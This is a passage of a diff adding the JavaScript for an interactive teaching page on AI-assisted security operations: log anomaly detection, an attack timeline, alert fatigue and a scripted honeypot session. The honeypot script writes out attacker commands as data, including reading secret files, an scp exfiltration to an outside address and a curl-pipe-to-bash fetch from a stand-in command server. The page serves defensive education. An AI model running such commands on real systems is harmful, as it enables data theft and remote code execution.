+const base = { rpm: med(F.map(f => f.rpm)), uniq: med(F.map(f => f.uniq)), sens: med(F.map(f => f.sens)), err: med(F.map(f => f.err)) };
+const score = (f) => Math.max(Math.log(f.rpm / base.rpm) / Math.log(4), Math.log(f.uniq / base.uniq) / Math.log(4), (f.sens - base.sens) / .25, (f.err - base.err) / .35);
+const aiHits = F.filter(f => score(f) > 1.5).sort((a, b) => score(b) - score(a));
+
+function finish1() {
+  if (!running) return;
+  running = false; clearInterval(tick); $("done1").disabled = true; $("logbox").classList.add("locked");
+  const found = [...flagged].filter(ip => AGENTS.has(ip)).length, wrong = [...flagged].filter(ip => !AGENTS.has(ip)).length;
+  document.querySelectorAll("#logrows tr").forEach(tr => {
+    const ip = tr.dataset.ip, a = AGENTS.has(ip), f = flagged.has(ip);
+    tr.className = a && f ? "hit" : a ? "miss" : f ? "flag" : "";
+  });
+  $("res1").innerHTML = `<h3>You found <span class="${found === 3 ? "okc" : "orange"}">${found} of 3</span> attackers${wrong ? `, and flagged <span class="badc">${wrong} innocent visitor${wrong > 1 ? "s" : ""}</span>` : ""}.</h3>
+<p class="dim" style="margin-top:6px">Red rows are attackers you missed. And this was only 64 lines: the full log this morning has ${rows.length.toLocaleString("en")} lines, and a real company sees millions a day.</p>
+<button class="btn" id="askai" style="margin-top:14px">Now let the AI read the whole log</button>`;
+  $("res1").classList.add("on");
+  $("askai").onclick = runAI;
+}
+
+function runAI() {
+  $("askai").disabled = true; $("ai1").classList.add("on");
+  const total = rows.length, t0 = performance.now(), dur = 1200;
+  const step = (now) => {
+    const k = Math.min(1, (now - t0) / dur);
+    $("scanned").textContent = Math.round(total * k).toLocaleString("en");
+    if (k < 1) return requestAnimationFrame(step);
+    $("scanTime").textContent = `in ${(dur / 1000).toFixed(1)} seconds, compared with how the ${F.length - aiHits.length} normal visitors behave`;
+    $("aicards").innerHTML = aiHits.map(f => {
+      const why = [];
+      if (f.rpm > base.rpm * 10) why.push(`<b>${Math.round(f.rpm)}</b> requests a minute (normal ≈ ${Math.round(base.rpm)})`);
+      if (f.uniq > base.uniq * 4) why.push(`<b>${f.uniq}</b> different pages (normal ≈ ${base.uniq})`);
+      if (f.sens > .3) why.push(`<b>${Math.round(f.sens * 100)}%</b> of requests aim at secret files and admin pages (normal: 0%)`);
+      if (f.rpm < base.rpm * 10) why.push(`slow, so a speed rule would miss it`);
+      return `<div class="card hot"><h3>${esc(f.ip)}</h3>${why.map(w => `<p>• ${w}</p>`).join("")}</div>`;
+    }).join("");
+    $("aikick").innerHTML = `AI found <span class="orange">all ${aiHits.length}</span>, with no rule written by anyone, and no innocent visitor flagged. It learned what <i>normal</i> looks like and spotted who doesn’t fit.`;
+    document.querySelectorAll("#logrows tr").forEach(tr => { if (AGENTS.has(tr.dataset.ip)) tr.className = "hit"; else if (flagged.has(tr.dataset.ip)) tr.className = "flag"; });
+  };
+  requestAnimationFrame(step);
+}
+$("to2").onclick = () => show(1);
+
+/* ---------- act 2: the race (illustrative timeline, minutes after 09:00) ---------- */
+const STAGES = ["Recon", "Plan", "Harvest", "Exploit", "Move", "Act"];
+const STAGE_AT = [0, 12, 28, 70, 110, 160];            // attack progress if nobody stops it
+const END = 280;                                        // 13:40
+const A_EVENTS = [
+  [2, "Rule fires: “high request rate” from 203.0.113.10. Queued as alert #318."],
+  [5, "203.0.113.23 trips the same rule. Alert #341 in the queue."],
+  [12, "Attackers map the site and pick the weakest path.", "atk"],
+  [28, "Secrets harvested from an exposed backup file.", "atk"],
+  [70, "Stolen keys work: attackers are inside.", "atk"],
+  [110, "They move to the finance server with a stolen account.", "atk"],
+  [160, "Customer data copied out. Nobody has looked yet.", "atk"],
+  [255, "Analyst finally reaches alert #318. Investigation starts."],
+  [262, "Too late: logs show data left the network at 11:40."]
+];
+let simT = 0, timer2 = null, speed = 1, approvedAt = null, aiReadyAt = null, ranOnce = false;
+const qA = (m) => Math.min(1240, Math.round(m * 9 + (m > 60 ? (m - 60) * 3 : 0)));
+const fmt = (m) => { const mm = 9 * 60 + Math.floor(m); return `${String(Math.floor(mm / 60)).padStart(2, "0")}:${String(mm % 60).padStart(2, "0")}`; };
+const drawTrack = (id, reached, stopped) => { $(id).innerHTML = STAGES.map((s, i) => `<div class="stg ${stopped !== null && i > stopped ? "" : i <= reached ? (stopped !== null && i === stopped ? "stop" : "on") : ""}">${s}</div>`).join(""); };
+const say = (id, m, txt, cls = "") => { const li = document.createElement("li"); li.innerHTML = `<span class="t">${fmt(m)}</span><span class="${cls === "atk" ? "orange" : cls === "ok" ? "okc" : cls === "ai" ? "blue" : ""}">${txt}</span>`; $(id).prepend(li); };
+
+function reset2() {
+  clearInterval(timer2); timer2 = null; simT = 0; approvedAt = null; aiReadyAt = null;
+  ["feedA", "feedB"].forEach(id => $(id).innerHTML = "");
+  drawTrack("trackA", -1, null); drawTrack("trackB", -1, null);
+  $("qA").textContent = "0"; $("qbarA").style.width = "0"; $("qB").textContent = "0"; $("qbarB").style.width = "0";
+  $("stA").textContent = "not seen"; $("stB").textContent = "not seen"; $("stA").className = ""; $("stB").className = "";
+  $("outA").className = "outcome bad"; $("outB").className = "outcome good"; $("appr").classList.remove("on");
+  $("clock2").textContent = "09:00"; $("go2").disabled = false; $("go2").textContent = "Start the attack";
+}
+const doneA = new Set(), doneB = new Set();
+function step2() {
+  const prev = simT; simT += 1;              // one simulated minute per tick
+  $("clock2").textContent = fmt(simT);
+  // lane A
+  const reachedA = STAGE_AT.filter(x => x <= simT).length - 1;
+  drawTrack("trackA", reachedA, null);
+  const q = qA(simT); $("qA").textContent = q.toLocaleString("en"); $("qbarA").style.width = (q / 1240 * 100) + "%";
+  A_EVENTS.forEach(([m, txt, c], i) => { if (m > prev && m <= simT) say("feedA", m, txt, c); });
+  if (simT >= 262 && !doneA.has("out")) { doneA.add("out"); $("stA").textContent = "never seen"; $("stA").className = "badc"; $("outA").textContent = "Detected after 4 h 15 min. Attackers reached every stage: data stolen."; $("outA").classList.add("on"); }
+  // lane B
+  const stopIdx = approvedAt === null ? null : STAGE_AT.filter(x => x <= approvedAt).length - 1;
+  const reachedB = stopIdx !== null ? stopIdx : STAGE_AT.filter(x => x <= simT).length - 1;
+  drawTrack("trackB", reachedB, stopIdx);
+  if (simT >= 3 && !doneB.has(3)) { doneB.add(3); say("feedB", 3, "AI: 3 visitors behave unlike anyone normal, including a slow one.", "ai"); $("stB").textContent = "caught"; $("stB").className = "okc"; }
+  if (simT >= 4 && !doneB.has(4)) { doneB.add(4); say("feedB", 4, "AI: linked to a known AI-agent campaign from threat intel.", "ai"); }
+  if (simT >= 5 && !doneB.has(5)) { doneB.add(5); say("feedB", 5, "AI: brief ready. Waiting for the analyst…", "ai"); $("qB").textContent = "1"; $("qbarB").style.width = "4%"; $("appr").classList.add("on"); aiReadyAt = 5; }
+  if (approvedAt === null) STAGE_AT.forEach((m, i) => { if (i > 0 && m > prev && m <= simT) say("feedB", m, `Still waiting for approval: attackers reach “${STAGES[i]}”.`, "atk"); });
+  if (simT >= END) { clearInterval(timer2); timer2 = null; $("go2").disabled = true; $("go2").textContent = "Done"; $("to3").disabled = false; ranOnce = true; if (approvedAt === null) { $("outB").className = "outcome bad on"; $("outB").textContent = "Detected in 3 min, but nobody approved. AI recommends; only a human can act."; } }
+}
+function run2() {
+  clearInterval(timer2);
+  timer2 = setInterval(step2, 220 / speed);
+}
+$("go2").onclick = () => { if (timer2) return; if (simT >= END) reset2(); doneA.clear(); doneB.clear(); $("go2").disabled = true; run2(); };
+$("fast2").onclick = () => { speed = speed === 1 ? 2 : speed === 2 ? 4 : 1; $("fast2").textContent = `Speed: ${speed}×`; if (timer2) run2(); };
+$("reset2").onclick = () => { doneA.clear(); doneB.clear(); reset2(); };
+$("yes").onclick = () => {
+  if (approvedAt !== null) return;
+  approvedAt = Math.max(simT, 5); $("appr").classList.remove("on");
+  const stopIdx = STAGE_AT.filter(x => x <= approvedAt).length - 1;
+  say("feedB", approvedAt, `Analyst approves. Firewall blocks all 3 attackers (24 h).`, "ok");
+  $("outB").textContent = `Stopped at ${fmt(approvedAt)}, ${approvedAt} min after the attack began, at “${STAGES[stopIdx]}”. Nothing stolen.`; $("outB").classList.add("on");
+};
+reset2();
+$("to3").onclick = () => show(2);
+$("to4").onclick = () => show(3);
+$("to5").onclick = () => show(4);
+
+
+
+/* ---------- act 3: alert fatigue dashboard (illustrative model) ---------- */
+const PER_HOUR = [110, 140, 190, 170, 130, 160, 190, 150];      // 1,240 alerts in an 8-hour shift
+const TICKS = 96;                                                // one tick = 5 simulated minutes
+const ATTACK_TICK = 66;                                          // 13:30
+const HUMAN_TICKS = [9, 22, 37, 51, ATTACK_TICK, 83];            // incidents the AI hands to the analyst
+const NOISE = [["l", "Failed login · user andi · 10.10.2.31"], ["l", "Port scan · 10.10.0.5 (vulnerability scanner)"], ["m", "AV: potentially unwanted app · laptop-hr-07"],
+  ["l", "DNS query to newly seen domain · cdn-assets-77.example"], ["m", "Impossible travel · finance-01 (VPN exit)"], ["l", "Firewall deny · 203.0.113.0/24 → :22"],
+  ["l", "Password expired · user rina"], ["m", "Large upload · sales-03 → cloud drive"], ["l", "USB storage connected · ops-12"], ["l", "Certificate expiring · intranet"]];
+const AI_LINES = [["Auto-closed 48 × “Port scan” from the internal vulnerability scanner (scheduled)", "a"], ["Merged 23 failed logins for andi → expired password, user notified", "a"],
+  ["Auto-closed 31 × “Impossible travel”: known corporate VPN exit", "a"], ["Grouped 17 AV detections → 1 incident: same adware on 4 laptops", "a"],
+  ["Auto-closed 12 × “Large upload”: approved backup job", "a"], ["Enriched 9 DNS alerts with threat intel: all benign CDNs", "a"]];
+const HUMAN_LINES = ["Incident · adware on 4 HR laptops · approve cleanup?", "Incident · brute force on VPN from 1 IP · approve block?", "Incident · new admin account created at night · confirm?",
+  "Incident · phishing email reported by 6 staff · approve purge?", "REAL ATTACK · stolen key used from 203.0.113.23 · approve block?", "Incident · data upload to unknown site · review"];
+let fT = 0, fTimer = null, fSpeed = 1, fDone = false;
+const A = { inc: 0, done: 0, fat: 0, q: [], spark: [] }, B = { inc: 0, auto: 0, hum: 0, fat: 0, open: 0, spark: [] };
+let aAttackPos = null, aAttackSeen = false, bAttackAt = null;
+const fClock = (t) => { const m = 8 * 60 + t * 5; return `${String(Math.floor(m / 60)).padStart(2, "0")}:${String(m % 60).padStart(2, "0")}`; };
+const fatLabel = (f) => `${Math.round(f * 100)}% · ${f < .35 ? "fresh" : f < .65 ? "tired" : "exhausted"}`;
+const fatColor = (f) => f < .35 ? "#30D158" : f < .65 ? "#FF9F0A" : "#FF6B5E";
+function feed(id, tm, pr, txt) {
+  const ul = $(id), li = document.createElement("li");
+  li.innerHTML = `<span class="tm">${tm}</span><span class="pr ${pr}">${pr === "h" ? "HIGH" : pr === "m" ? "MED" : pr === "a" ? "AI" : "LOW"}</span><span>${esc(txt)}</span>`;
+  ul.prepend(li); while (ul.children.length > 9) ul.lastChild.remove();
+}
+function spark(id, arr) {
+  const max = 1240, w = 400, h = 90;
+  const pts = arr.map((v, i) => `${(i / (TICKS - 1) * w).toFixed(1)},${(h - 4 - v / max * (h - 8)).toFixed(1)}`).join(" ");
+  $(id).innerHTML = `<line x1="0" y1="${h - 4}" x2="${w}" y2="${h - 4}" stroke="#2C2C33" stroke-width="1"/>` + (arr.length > 1 ? `<polyline points="${pts}" fill="none" stroke="${id === "aSpark" ? "#E07A00" : "#2997FF"}" stroke-width="2.5" vector-effect="non-scaling-stroke"/>` : "");
+}
+function fReset() {
+  clearInterval(fTimer); fTimer = null; fT = 0; fDone = false;
+  Object.assign(A, { inc: 0, done: 0, fat: 0, q: [], spark: [], cap: 0 }); Object.assign(B, { inc: 0, auto: 0, hum: 0, fat: 0, open: 0, spark: [] });
+  aAttackPos = null; aAttackSeen = false; bAttackAt = null; rseed = 11;
+  ["aFeed", "bFeed"].forEach(id => $(id).innerHTML = ""); spark("aSpark", []); spark("bSpark", []);
+  ["aIn", "aDone", "aQ", "bIn", "bAuto", "bHum"].forEach(id => $(id).textContent = "0");
+  ["a", "b"].forEach(s => { $(s + "Fat").style.width = "0"; $(s + "FatT").textContent = fatLabel(0); });
+  $("aMiss").classList.remove("on"); $("bMiss").classList.remove("on"); $("fsum").classList.remove("on");
+  $("clock3").textContent = "08:00"; $("go4").disabled = false; $("go4").textContent = "Start the shift";
+}
+let rseed = 11;
+const r2 = () => { rseed = (rseed * 1103515245 + 12345) % 2147483648; return rseed / 2147483648; };
+let carry = 0;
+function fStep() {
+  const h = Math.min(7, Math.floor(fT / 12)); carry += PER_HOUR[h] / 12;
+  const n = Math.floor(carry); carry -= n; const tm = fClock(fT);
+  // Analyst A: every alert lands in the queue
+  for (let i = 0; i < n; i++) A.q.push(fT === ATTACK_TICK && i === 0 ? "ATTACK" : "noise");
+  if (fT === ATTACK_TICK) aAttackPos = A.done + A.q.indexOf("ATTACK") + 1;
+  A.inc += n;
+  const cap = (12 * (1 - .45 * A.fat)) / 12; A.cap = (A.cap || 0) + cap;
+  while (A.cap >= 1 && A.q.length) { A.cap -= 1; const x = A.q.shift(); A.done++; if (x === "ATTACK") aAttackSeen = true; }
+  A.fat = Math.min(.95, A.fat + n * .0006 + .004);
+  if (n) { const k = NOISE[Math.floor(r2() * NOISE.length)]; feed("aFeed", tm, k[0], k[1] + (n > 1 ? `  (+${n - 1} more)` : "")); }
+  if (fT === ATTACK_TICK) feed("aFeed", tm, "h", `Cloud key used from 203.0.113.23 · queued as #${aAttackPos}`);
+  // Analyst B: AI closes or groups the noise, hands over incidents
+  B.inc += n; const toHuman = HUMAN_TICKS.includes(fT) ? 1 : 0; B.auto += n - toHuman; B.hum += toHuman;
+  if (toHuman) { B.open += 1; feed("bFeed", tm, fT === ATTACK_TICK ? "h" : "m", HUMAN_LINES[HUMAN_TICKS.indexOf(fT)]); if (fT === ATTACK_TICK) bAttackAt = fT; }
+  else if (fT % 4 === 1) { const k = AI_LINES[Math.floor(fT / 4) % AI_LINES.length]; feed("bFeed", tm, k[1], k[0]); }
+  if (B.open && !toHuman) B.open = 0;                       // analyst decides within one tick
+  B.fat = Math.min(.95, B.fat + toHuman * .01 + .0025);
+  A.spark.push(A.q.length); B.spark.push(B.open);
+  // paint
+  $("clock3").textContent = tm;
+  $("aIn").textContent = A.inc.toLocaleString("en"); $("aDone").textContent = A.done; $("aQ").textContent = A.q.length.toLocaleString("en");
+  $("bIn").textContent = B.inc.toLocaleString("en"); $("bAuto").textContent = B.auto.toLocaleString("en"); $("bHum").textContent = B.hum;
+  [["a", A.fat], ["b", B.fat]].forEach(([s, f]) => { $(s + "Fat").style.width = (f * 100) + "%"; $(s + "Fat").style.background = fatColor(f); $(s + "FatT").textContent = fatLabel(f); });
+  spark("aSpark", A.spark); spark("bSpark", B.spark);
+  if (fT === ATTACK_TICK + 1) { $("bMiss").textContent = `Real attack escalated at 13:30, approved by the analyst at ${fClock(ATTACK_TICK + 1)}.`; $("bMiss").classList.add("on"); }
+  fT++;
+  if (fT >= TICKS) fEnd();
+}
+function fEnd() {
+  clearInterval(fTimer); fTimer = null; fDone = true; $("go4").textContent = "Run again"; $("go4").disabled = false; $("to4").disabled = false;
+  $("aMiss").textContent = aAttackSeen ? "Real attack handled late." : `Real attack missed: it was alert #${aAttackPos} in the queue and nobody reached it by 16:00.`; $("aMiss").classList.add("on");
+  const R = [
+    ["Alerts a human had to look at", A.inc.toLocaleString("en"), `${B.hum} incidents`],
+    ["Handled by the end of the shift", `${A.done} of ${A.inc.toLocaleString("en")}`, `${B.hum} of ${B.hum}, plus ${B.auto.toLocaleString("en")} closed or grouped by AI`],
+    ["Still waiting at 16:00", A.q.length.toLocaleString("en"), "0"],
+    ["The real attack at 13:30", aAttackSeen ? "handled late" : `missed (alert #${aAttackPos})`, "caught and approved in 5 min"],
+    ["Alert fatigue at 16:00", fatLabel(A.fat), fatLabel(B.fat)]
+  ];
+  $("fRows").innerHTML = R.map(r => `<tr><td>${r[0]}</td><td class="a">${esc(r[1])}</td><td class="b">${esc(r[2])}</td></tr>`).join("");
+  $("fsum").classList.add("on");
+}
+function fRun() { clearInterval(fTimer); fTimer = setInterval(fStep, 300 / fSpeed); }
+$("go4").onclick = () => { if (fTimer) return; if (fDone || fT > 0) { fReset(); carry = 0; } $("go4").disabled = true; $("go4").textContent = "Shift running…"; fRun(); };
+$("fast4").onclick = () => { fSpeed = fSpeed === 1 ? 2 : fSpeed === 2 ? 4 : 1; $("fast4").textContent = `Speed: ${fSpeed}×`; if (fTimer) fRun(); };
+$("reset4").onclick = () => { fReset(); carry = 0; };
+fReset();
+
+/* ---------- act 4: the AI honeypot (scripted session, simulated LLM replies) ---------- */
+const baits = { env: true, db: true, admin: true };
+document.querySelectorAll(".bait").forEach(b => b.onclick = () => {
+  if (hpRunning) return;
+  const k = b.dataset.b; baits[k] = !baits[k]; b.setAttribute("aria-pressed", baits[k]);
+});
+const P = (h = "srv-backup-02") => `<span class="p">backup-svc@${h}:~$</span> `;
+function session() {
+  const files = ["drwxr-xr-x  logs/", "drwxr-xr-x  old/", "-rw-r--r--  rotate.sh"];
+  if (baits.env) files.push("-rw-------  .env");
+  if (baits.db) files.push("-rw-r-----  customers_2026.sql   48M");
+  if (baits.admin) files.push("-rw-------  admin_portal_creds.txt");
+  const S = [
+    { cmd: "ssh backup-svc@srv-backup-02   # password found in a public repo", out: "Welcome to Ubuntu 22.04.4 LTS (GNU/Linux 5.15.0-91-generic x86_64)\nLast login: Thu Dec 17 22:41:07 2026 from 10.20.4.11", min: 1, host: "",
+      alert: ["h", "Login on the decoy server from 203.0.113.23: every keystroke is now recorded"], ioc: ["203.0.113.23"], tech: ["T1078 Valid Accounts"] },
+    { cmd: "whoami; hostname", out: "backup-svc\nsrv-backup-02.corp.local", min: 1, tech: ["T1033 User Discovery"] },
+    { cmd: "ls -la /opt/backup", out: files.join("\n"), min: 2, tech: ["T1083 File Discovery"] }
+  ];
+  if (baits.env) S.push(
+    { cmd: "cat /opt/backup/.env", out: "DB_HOST=10.20.30.40\nAWS_ACCESS_KEY_ID=AKIAQ3EXAMPLE7CANARY\nAWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLE", min: 2,
+      alert: ["h", "Bait read: /opt/backup/.env"], tech: ["T1552.001 Credentials in Files"] },
+    { cmd: "aws sts get-caller-identity   # trying the stolen key", out: '{ "UserId": "AIDAEXAMPLE4TRAP", "Account": "441000000000", "Arn": "arn:aws:iam::441000000000:user/backup-sync" }', min: 4,
+      alert: ["c", "Canary cloud key USED. No real permissions, 100% attacker"], tech: ["T1078.004 Cloud Accounts"] });
+  if (baits.db) S.push(
+    { cmd: "head -n 3 /opt/backup/customers_2026.sql", out: "INSERT INTO customers VALUES ('C-00017','Sari Wulandari','sari.w@example.com','0812-0000-0017');\nINSERT INTO customers VALUES ('C-00018','Budi Hartono','budi.h@example.com','0812-0000-0018');\nINSERT INTO customers VALUES ('C-00019','Dewi Anggraini','dewi.a@example.com','0812-0000-0019');", min: 3,
+      alert: ["h", "Decoy database opened. Every record is fake and watermarked"] },
+    { cmd: "scp /opt/backup/customers_2026.sql agent@198.51.100.77:/drop/", out: "customers_2026.sql                       100%   48MB   6.1MB/s   00:07", min: 9,
+      alert: ["c", "Exfiltration of watermarked decoy data to 198.51.100.77"], ioc: ["198.51.100.77"], tech: ["T1048 Exfiltration"] });
+  if (baits.admin) S.push(
+    { cmd: "cat /opt/backup/admin_portal_creds.txt", out: "url:  https://admin.corp.local\nuser: it-admin\npass: Spring2026!", min: 2, alert: ["h", "Bait read: admin password file"] },
+    { cmd: "curl -s -u it-admin:Spring2026! https://admin.corp.local/api/users", out: '[{"id":1,"user":"it-admin","role":"superuser"},{"id":2,"user":"finance-01","role":"approver"},{"id":3,"user":"hr-02","role":"viewer"}]', min: 6,
+      alert: ["c", "Login to the decoy admin portal with the planted password"], tech: ["T1078 Valid Accounts"] });
+  S.push(
+    { cmd: "curl -s http://swarmclaw-c2.example/stage2.sh | bash", out: "curl: (6) Could not resolve host: swarmclaw-c2.example", min: 2,
+      alert: ["h", "Attacker’s command server captured (outbound traffic is blocked)"], ioc: ["swarmclaw-c2.example"], tech: ["T1105 Tool Transfer"] });
+  if (baits.env || baits.db || baits.admin) S.push(
+    { cmd: "ssh admin@10.20.30.40   # pivot to the database host", out: "Welcome to fin-db-01 (Oracle Linux 8.9)\n" + P("fin-db-01") + "<span class=\"c\">… the honeypot just invented a second server</span>", min: 8,
+      alert: ["i", "Lateral move into a second fake server, generated on the fly"], tech: ["T1021.004 Remote SSH"] });
+  S.push({ cmd: "exit", out: "logout\nConnection to srv-backup-02 closed.", min: 1 });
+  return S;
+}
+let hpRunning = false, hpTimer = null, hpSpeed = 1, hpCmds = 0, hpMins = 0;
+const iocs = new Set(), techs = new Set();
+function hpReset() {
+  clearTimeout(hpTimer); hpRunning = false; hpCmds = 0; hpMins = 0; iocs.clear(); techs.clear();
+  $("tty").innerHTML = '<span class="c">Waiting for the agent…</span>'; $("hpAlerts").innerHTML = ""; $("hpIoc").innerHTML = ""; $("hpTech").innerHTML = "";
+  $("kCmd").textContent = "0"; $("kMin").textContent = "0"; $("hpSum").classList.remove("on"); $("go3").disabled = false;
+  document.querySelectorAll(".bait").forEach(b => b.disabled = false);
+}
+function hpAlert(sev, txt) {
+  const li = document.createElement("li");
+  li.innerHTML = `<span class="sev ${sev}">${sev === "c" ? "CRITICAL" : sev === "h" ? "HIGH" : "INFO"}</span><span>${esc(txt)}</span>`;
+  $("hpAlerts").prepend(li);
+}
+function hpRun() {
+  hpReset(); hpRunning = true; $("go3").disabled = true; $("go3").textContent = "Agent inside…"; document.querySelectorAll(".bait").forEach(b => b.disabled = true);
+  const S = session(); const tty = $("tty"); tty.innerHTML = ""; let i = 0;
+  const wait = (ms) => ms / hpSpeed;
+  const next = () => {
+    if (i >= S.length) return finish3(S);
+    const s = S[i++]; let k = 0;
+    const prompt = s.host === "" ? '<span class="c">attacker$</span> ' : P();
+    tty.insertAdjacentHTML("beforeend", prompt + '<span class="g" id="typing"></span>');
+    const type = () => {
+      const el = $("typing");
+      if (k < s.cmd.length) { el.textContent = s.cmd.slice(0, ++k); tty.scrollTop = tty.scrollHeight; hpTimer = setTimeout(type, wait(22)); return; }
+      el.removeAttribute("id");
+      hpTimer = setTimeout(() => {
+        tty.insertAdjacentHTML("beforeend", "\n" + (s.out.includes("<span") ? s.out : esc(s.out)) + "\n\n");
+        tty.scrollTop = tty.scrollHeight;
+        hpCmds++; hpMins += s.min; $("kCmd").textContent = hpCmds; $("kMin").textContent = hpMins;
+        if (s.alert) hpAlert(s.alert[0], s.alert[1]);
+        (s.ioc || []).forEach(x => { if (!iocs.has(x)) { iocs.add(x); $("hpIoc").insertAdjacentHTML("beforeend", `<span>${esc(x)}</span>`); } });
+        (s.tech || []).forEach(x => { if (!techs.has(x)) { techs.add(x); $("hpTech").insertAdjacentHTML("beforeend", `<span>${esc(x)}</span>`); } });
+        hpTimer = setTimeout(next, wait(900));
+      }, wait(450));
+    };
+    type();
+  };
+  next();
+}
+function finish3(S) {
+  hpRunning = false; $("go3").disabled = false; $("go3").textContent = "Run again"; $("to5").disabled = false;
+  document.querySelectorAll(".bait").forEach(b => b.disabled = false);
+  const n = [baits.env, baits.db, baits.admin].filter(Boolean).length;
+  const text = n === 0
+    ? `With no bait planted, the agent looked around for ${hpMins} minutes, found nothing worth taking and left.\nWe learned its address and one command server, little else. Bait is what makes a honeypot pay off.`
+    : `The agent spent ${hpMins} minutes inside a server that does not exist and ran ${hpCmds} commands, all recorded.\n\nWhat we learned: its address (203.0.113.23)${iocs.has("198.51.100.77") ? ", its drop server (198.51.100.77)" : ""} and its command server (swarmclaw-c2.example).\nIts playbook: ${[...techs].map(t => t.split(" ")[0]).join(" → ")}.\n\nReal data touched: none. Real servers touched: 0.\nRecommended (analyst approval): block the addresses, sinkhole the domain, and change the real backup-svc password, because that leak is real.`;
+  $("hpSumText").textContent = text; $("hpSum").classList.add("on");
+}
+$("go3").onclick = () => { if (!hpRunning) hpRun(); };
+$("fast3").onclick = () => { hpSpeed = hpSpeed === 1 ? 2 : hpSpeed === 2 ? 4 : 1; $("fast3").textContent = `Speed: ${hpSpeed}×`; };
+$("reset3").onclick = () => { hpReset(); $("go3").textContent = "Release the AI agent"; };
+
+/* ---------- act 5: compare ---------- */
+function fillCompare() {
+  const ap = approvedAt;
+  const stopIdx = ap === null ? null : STAGE_AT.filter(x => x <= ap).length - 1;
+  $("cmpLead").textContent = ranOnce ? "Results from your run of the race (illustrative simulation)." : "Run the race in act 2 to fill in your own result. Shown here: a typical run (illustrative simulation).";
+  const bTime = ap === null ? (ranOnce ? "never approved" : "5 min (typical)") : `${ap} min`;
+  $("big3").innerHTML = `<div><b class="badc">4 h 15 min</b><span>to detect without AI</span></div><div><b class="okc">3 min</b><span>to detect with AI</span></div><div><b>1,240 → 1</b><span>alerts a human must read, vs one AI brief</span></div>`;
+  const R = [
+    ["Time to detect", "4 h 15 min (alert waited in a queue)", "3 min"],
+    ["Time to stop the attack", "after the damage", bTime],
+    ["Furthest the attackers got", "Act: data stolen", stopIdx === null ? (ranOnce ? "Act: no one approved the block" : "Recon (typical)") : STAGES[stopIdx]],
+    ["The slow, stealthy agent", "never seen by the rules", "caught: it asked for secret files"],
+    ["What the analyst did", "read alerts one by one", "read 1 brief, made 1 decision"],
+    ["Who decided to block", "nobody, in time", "a human, on AI’s recommendation"],
+    ["What we learned about the attacker", "only what was left after the damage", "its addresses, tools and playbook, from the AI honeypot"],
+    ["The analyst at the end of the day", "exhausted, buried in 1,240 alerts", "fresh: 6 real decisions, noise closed by AI"]
+  ];
+  $("cmpRows").innerHTML = R.map(r => `<tr><td>${r[0]}</td><td class="a">${r[1]}</td><td class="b">${esc(r[2])}</td></tr>`).join("");
+}
+
+const fromHash = () => { const m = location.hash.match(/^#act-([1-5])$/); return m ? +m[1] - 1 : 0; };
+if (fromHash()) show(fromHash());
+}
+</script>
+</body>
+</html>
